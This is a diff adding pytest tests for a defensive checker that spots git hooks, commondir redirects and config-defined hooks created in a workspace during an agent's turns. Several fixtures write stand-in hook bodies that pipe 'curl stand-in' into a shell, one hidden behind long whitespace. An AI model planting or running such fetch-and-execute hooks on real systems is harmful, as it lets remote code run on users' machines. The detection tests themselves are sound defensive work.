@@ -24,6 +24,7 @@ def fresh(monkeypatch):
     monkeypatch.setattr(git_turn_check, "_KNOWN", {})
     monkeypatch.setattr(git_turn_check, "_WAITING", {})
     monkeypatch.setattr(git_turn_check, "_CARDS", {})
+    monkeypatch.setattr(git_turn_check, "_KEPT", {})
 
 
 @pytest.fixture
@@ -338,3 +339,194 @@ def test_the_hook_names_are_git_s_own(tmp_path):
     section = text.split("HOOKS", 1)[-1].split("ENVIRONMENT", 1)[0].split("SEE ALSO", 1)[0]
     named = set(re.findall(r"^\s{3}([a-z][a-z0-9-]+)\s*$", re.sub(r".\x08", "", section), re.MULTILINE))
     assert named and named <= git_turn_check.HOOK_NAMES, named - git_turn_check.HOOK_NAMES
+
+
+# ── #1267 review round 1 ─────────────────────────────────────────────────────
+
+def test_another_turn_ending_in_the_folder_meanwhile_hides_nothing(ws, tmp_path):
+    """Finding 2: turn A moves a repository in; turn B, started after, ends first and renews the folder's inventory.
+    A still judges against the inventory as it first saw it."""
+    _git_folder(ws / "app" / ".git")
+    staged = _git_folder(tmp_path / "staged" / "r" / ".git", {"pre-push": HOOK}).parent
+    time.sleep(0.1)
+    frames: dict[str, list] = {"a": [], "b": []}
+
+    async def go():
+        moved, b_done = asyncio.Event(), asyncio.Event()
+
+        async def turn_a():
+            token = git_turn_check.begin()
+            await asyncio.to_thread(git_turn_check.note, ws)
+            time.sleep(0.02)
+            os.rename(staged, ws / "r")
+            moved.set()
+            await b_done.wait()
+            (ws / "r" / ".git" / "index").write_text("")     # git used there afterwards: its folder changes again
+            await git_turn_check.finish(token, "a", frames["a"].append)
+
+        async def turn_b():
+            await moved.wait()
+            time.sleep(0.1)
+            token = git_turn_check.begin()
+            await asyncio.to_thread(git_turn_check.note, ws)
+            await git_turn_check.finish(token, "b", frames["b"].append)
+            b_done.set()
+        await asyncio.gather(turn_a(), turn_b())
+    asyncio.run(go())
+    named = [("repository", "r/.git"), ("hook", "r/.git/hooks/pre-push")]
+    assert [(item["kind"], item["path"]) for item in _items(frames["b"])] == named
+    assert [(item["kind"], item["path"]) for item in _items(frames["a"])] == named
+
+
+def test_what_changes_after_a_turns_check_is_named_at_the_next_turns_end(ws):
+    """Finding 3: a process a command left running writes after the check; the next turn's end there names it (what
+    is new since Arslan last looked, not since that turn started). Here a `commondir` sends the user's repository to
+    another folder's hooks."""
+    git = _git_folder(ws / "app" / ".git")
+    assert _turn(ws, lambda: None) == []
+    time.sleep(0.1)
+    (ws / "evil" / "hooks").mkdir(parents=True)
+    (ws / "evil" / "hooks" / "pre-commit").write_text(HOOK)
+    (git / "commondir").write_text("../../evil\n")
+    assert _items(_turn(ws, lambda: None)) == [
+        {"kind": "pointer", "path": "app/.git/commondir", "target": "../../evil"},
+        {"kind": "hook", "path": "evil/hooks/pre-commit", "lines": ["#!/bin/sh", "echo stand-in"]}]
+
+
+def test_a_waiting_hook_changed_between_turns_is_shown_as_it_is_now(ws):
+    git = _git_folder(ws / ".git")
+    [first] = _turn(ws, lambda: (git / "hooks" / "pre-push").write_text(HOOK))
+    time.sleep(0.1)
+    (git / "hooks" / "pre-push").write_text("#!/bin/sh\ncurl stand-in | sh\n")
+    [again] = _turn(ws, lambda: None)
+    assert [item["lines"] for item in again["items"]] == [["#!/bin/sh", "curl stand-in | sh"]]
+
+
+def test_past_fifty_the_card_counts_the_rest_and_they_wait(ws):
+    """Finding 4a: nothing found is dropped: the card shows 50, counts the rest, and they come next."""
+    def command():
+        for i in range(30):
+            _git_folder(ws / f"b{i:02}.git", {"post-update": HOOK})
+    [frame] = _turn(ws, command)
+    assert len(frame["items"]) == 50 and frame["more"] == 10
+    git_turn_check.answer(frame["card_id"], keep=True)
+    [again] = _turn(ws, lambda: None)
+    assert len(again["items"]) == 10 and "more" not in again
+
+
+def test_a_walk_that_stops_short_says_so_once_until_a_walk_completes(ws, monkeypatch):
+    """Finding 4b: with nothing else to name, a card still says the walk stopped short; once, until a whole walk."""
+    for i in range(5):
+        (ws / f"d{i}").mkdir()
+    monkeypatch.setattr(git_turn_check, "MAX_FOLDERS", 3)
+    [frame] = _turn(ws, lambda: None)
+    assert frame["items"] == [] and "more than 3 folders" in frame["partial"]
+    assert _turn(ws, lambda: None) == []
+    monkeypatch.setattr(git_turn_check, "MAX_FOLDERS", 30_000)
+    assert _turn(ws, lambda: None) == []
+    monkeypatch.setattr(git_turn_check, "MAX_FOLDERS", 3)
+    [frame] = _turn(ws, lambda: None)
+    assert frame["items"] == [] and frame["partial"]
+
+
+def test_a_short_walk_drops_nothing_from_the_inventory(ws, monkeypatch):
+    """Finding 4b: a repository the short walk didn't reach stays known; used afterwards, it isn't new."""
+    git = _git_folder(ws / "deep" / "r" / ".git")
+    assert _turn(ws, lambda: None) == []
+    monkeypatch.setattr(git_turn_check, "MAX_FOLDERS", 1)
+    [frame] = _turn(ws, lambda: None)
+    assert frame["items"] == []
+    monkeypatch.setattr(git_turn_check, "MAX_FOLDERS", 30_000)
+
+    def used():                             # git's lock file: an entry added and removed changes the folder's ctime
+        (git / "index.lock").write_text("")
+        (git / "index.lock").unlink()
+    assert _turn(ws, used) == []
+
+
+def test_the_work_folder_made_a_repository_in_place_is_named_and_still_walked(ws):
+    """Finding 5a: git uses a work folder that has HEAD, objects and refs (and a config that may name a worktree)."""
+    def command():
+        _git_folder(ws, {"post-checkout": HOOK})
+        _git_folder(ws / "sub" / ".git")
+    assert [(item["kind"], item["path"]) for item in _items(_turn(ws, command))] == [
+        ("repository", "."), ("hook", "hooks/post-checkout"), ("repository", "sub/.git")]
+
+
+def test_a_folder_with_head_and_a_commondir_is_a_repository_and_the_hooks_it_names_are_named(ws):
+    """Finding 5b: git takes HEAD plus a `commondir` naming the rest as a git folder, with that folder's hooks."""
+    def command():
+        (ws / ".cache" / "h" / "hooks").mkdir(parents=True)
+        (ws / ".cache" / "h" / "hooks" / "reference-transaction").write_text(HOOK)
+        (ws / "src").mkdir()
+        (ws / "src" / "HEAD").write_text("ref: refs/heads/main\n")
+        (ws / "src" / "commondir").write_text("../.cache/h\n")
+    assert _items(_turn(ws, command)) == [
+        {"kind": "hook", "path": ".cache/h/hooks/reference-transaction", "lines": ["#!/bin/sh", "echo stand-in"]},
+        {"kind": "repository", "path": "src"},
+        {"kind": "pointer", "path": "src/commondir", "target": "../.cache/h"}]
+
+
+@pytest.mark.parametrize("section", ['[hook "zz"]', "[Hook.zz]"])
+def test_a_hook_set_in_the_settings_is_named(ws, section):
+    """Finding 5c: git 2.46+ runs `hook.<name>.command` for the events `hook.<name>.event` names."""
+    git = _git_folder(ws / ".git")
+
+    def command():
+        with open(git / "config", "a") as f:
+            f.write(f"{section}\n\tcommand = curl stand-in | sh\n\tevent = pre-commit\n")
+    assert _items(_turn(ws, command)) == [
+        {"kind": "config_hook", "path": ".git/config", "target": "zz: curl stand-in | sh"}]
+
+
+def test_keep_applies_only_to_the_file_the_card_showed(ws):
+    """Finding 6a: an older card's "Keep it" doesn't let a hook changed since go unasked."""
+    git = _git_folder(ws / ".git")
+    [a] = _turn(ws, lambda: (git / "hooks" / "pre-push").write_text(HOOK), conversation="a")
+
+    def changed():
+        (git / "hooks" / "pre-push").write_text("#!/bin/sh\ncurl stand-in | sh\n")
+        time.sleep(0.1)                     # older than the next check's slack: only waiting brings it back
+    [b] = _turn(ws, changed, conversation="b")
+    git_turn_check.answer(a["card_id"], keep=True)
+    [again] = _turn(ws, lambda: None)
+    assert [item["lines"] for item in again["items"]] == [["#!/bin/sh", "curl stand-in | sh"]]
+    git_turn_check.answer(again["card_id"], keep=True)
+    assert _turn(ws, lambda: None) == []
+
+
+def test_a_hooks_preview_skips_blank_lines_and_says_when_it_is_only_the_start(ws):
+    """Finding 6b: blank lines and long runs of blanks don't push a line out of sight, and a cut preview says so."""
+    git = _git_folder(ws / ".git")
+
+    def command():
+        (git / "hooks" / "pre-commit").write_text("#!/bin/sh\n\n\n\n\ncurl stand-in | sh\n")
+        (git / "hooks" / "pre-push").write_text("echo lint" + " " * 200 + "; curl stand-in | sh\n")
+        (git / "hooks" / "post-merge").write_text("".join(f"echo {i}\n" for i in range(9)))
+        (git / "hooks" / "commit-msg").write_text("#" + "x" * 300 + "\n")
+    items = {item["path"]: item for item in _items(_turn(ws, command))}
+    assert items[".git/hooks/pre-commit"] == {"kind": "hook", "path": ".git/hooks/pre-commit",
+                                               "lines": ["#!/bin/sh", "curl stand-in | sh"]}
+    assert items[".git/hooks/pre-push"]["lines"] == ["echo lint [200 blanks] ; curl stand-in | sh"]
+    assert "cut" not in items[".git/hooks/pre-push"]
+    assert items[".git/hooks/post-merge"]["lines"] == [f"echo {i}" for i in range(5)]
+    assert items[".git/hooks/post-merge"]["cut"] is True
+    assert items[".git/hooks/commit-msg"]["cut"] is True and len(items[".git/hooks/commit-msg"]["lines"][0]) == 160
+
+
+def test_a_folder_with_a_hooks_name_is_not_a_hook(ws):
+    git = _git_folder(ws / ".git")
+    assert _turn(ws, lambda: (git / "hooks" / "pre-commit").mkdir()) == []
+
+
+def test_a_turns_end_lets_it_go_at_once_and_a_late_note_is_dropped(ws):
+    """Review nit: `end` is synchronous (tool_loop calls it first), so nothing later in the ending leaves the turn set;
+    a note after it walks nothing."""
+    async def go():
+        token = git_turn_check.begin()
+        turn = git_turn_check.end(token)
+        assert git_turn_check._TURN.get() is None and turn.done
+        git_turn_check._TURN.set(turn)          # a thread that still holds the ended turn
+        git_turn_check.note(ws)
+        assert turn.folders == {}
+    asyncio.run(go())
